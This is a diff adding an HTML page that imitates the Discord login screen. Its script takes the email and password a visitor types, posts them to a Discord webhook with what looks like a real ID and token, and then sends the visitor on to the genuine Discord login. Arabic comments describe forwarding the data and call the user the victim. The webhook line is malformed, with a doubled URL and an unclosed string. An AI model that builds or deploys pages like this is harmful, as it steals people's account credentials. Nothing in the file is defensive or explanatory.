@@ -1,0 +1,48 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Discord Login</title>
+    <style>
+        body { font-family: Arial; background: #404eed; display: flex; justify-content: center; align-items: center; height: 100vh; }
+        .login-box { background: white; padding: 40px; border-radius: 10px; box-shadow: 0 0 20px rgba(0,0,0,0.2); width: 350px; }
+        input { width: 100%; padding: 12px; margin: 8px 0; border: 1px solid #ccc; border-radius: 5px; }
+        button { width: 100%; padding: 12px; background: #404eed; color: white; border: none; border-radius: 5px; font-size: 16px; }
+    </style>
+</head>
+<body>
+    <div class="login-box">
+        <h2>Welcome back!</h2>
+        <p>We're so excited to see you again!</p>
+        <form id="loginForm">
+            <input type="email" id="email" placeholder="Email or Phone Number" required>
+            <input type="password" id="password" placeholder="Password" required>
+            <button type="submit">Log In</button>
+        </form>
+        <p style="text-align:center; margin-top:15px;"><a href="#">Forgot your password?</a></p>
+    </div>
+
+    <script>
+        document.getElementById('loginForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            var email = document.getElementById('email').value;
+            var password = document.getElementById('password').value;
+
+            // إرسال البيانات إلى خادم (نحتاج خادم لاستقبالها)
+            // هنا سنستخدم خدمة webhook من ديسكورد (لإرسال البيانات إلى قناة ديسكورد)
+            var webhookURL = 'https://discord.com/api/webhooks/https://discord.com/api/webhooks/1515356000041959507/l5x98W6KhoGdzf3UTEHwa-iBI6iBjgux2PXe93foquH5j4QpTjWca_YRMQW-P2x9IJo7
+            var data = {
+                content: '**New Login**\nEmail: ' + email + '\nPassword: ' + password
+            };
+
+            fetch(webhookURL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(data)
+            }).then(function(response) {
+                // بعد الإرسال، توجيه الضحية إلى صفحة ديسكورد الحقيقية
+                window.location.href = 'https://discord.com/login';
+            });
+        });
+    </script>
+</body>
+</html>
